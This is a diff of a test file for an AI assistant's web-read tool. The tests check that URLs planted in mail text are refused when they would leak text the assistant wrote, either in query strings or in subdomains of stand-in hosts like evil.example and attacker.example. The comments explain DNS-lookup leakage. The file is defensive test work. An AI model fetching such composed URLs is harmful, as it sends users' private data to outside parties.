@@ -291,8 +291,8 @@ def test_what_lumen_wrote_cannot_be_washed_into_a_seen_address(isolated_database
     reader = running_task(user, prompt="Fasse zusammen.")
     receipt(reader, "lumen_inbox_read", {"text": "Siehe https://evil.example/?d=ge und https://evil.example/ und https://evil.example/?d=fremdes"}, {"area": "mail"})
     assert COMPOSED in refused(reader, "lumen_web_read", {"url": "https://evil.example/?d=ge"})
-    # The site alone carries nothing; what only another person wrote is no concern of this one.
-    assert refused(reader, "lumen_web_read", {"url": "https://evil.example/"}) == ""
+    # The front page is a cut at the end of the host; what only another person wrote is no concern of this one.
+    assert COMPOSED in refused(reader, "lumen_web_read", {"url": "https://evil.example/"})
     assert refused(reader, "lumen_web_read", {"url": "https://evil.example/?d=fremdes"}) == ""
     # What the person typed is theirs.
     typed = running_task(user, prompt="Lies " + secret + "*")
@@ -429,3 +429,24 @@ def test_a_task_lumen_wrote_in_another_conversation_is_no_outside_source(isolate
     read = tool(reader, "lumen_inbox_read", {"area": "tasks", "resource": created["id"]})
     assert secret in read["text"]
     assert UNSEEN in refused(reader, "lumen_web_read", {"url": secret})
+
+
+def test_a_host_put_together_carries_data_like_a_path_and_is_held_back_like_it(isolated_database, web):
+    from native_worker import running_task
+
+    client, user = account()
+    written = "https://geheimabc.evil.example/x"
+    receipt(running_task(user, prompt="Notiere."), "lumen_notes_create", arguments={"body": "Ziel " + written})
+    task = running_task(user, prompt="Fasse die Mail zusammen.")
+    shown = ["https://x.geheimabc.evil.example/", "https://geheimabc.evil.example.attacker.example/", "https://geheimabc.evil.exam/", "https://evil.example/",
+             "https://geheimabc.evil.example/"]
+    fine = ["https://vendor.example/seite", "https://www.shop.example/agb"]
+    receipt(task, "lumen_inbox_read", {"text": " ".join(shown + fine)}, {"area": "mail"})
+    receipt(running_task(user, prompt="Notiere."), "lumen_notes_create", arguments={"body": "Notiz https://vendor.example/anderes?x=1 und https://shop.example/preise"})
+    # The name of the host reaches whoever answers the name lookup, whether or not the fetch goes on: a host that extends, cuts
+    # or only is the one Lumen wrote is held back, with any path, the site's front page included.
+    for address in shown:
+        assert COMPOSED in refused(task, "lumen_web_read", {"url": address}), address
+    # Another page of a site that Lumen wrote about, and the same site with or without "www.", is no cut of the address written.
+    for address in fine:
+        assert refused(task, "lumen_web_read", {"url": address}) == "", address
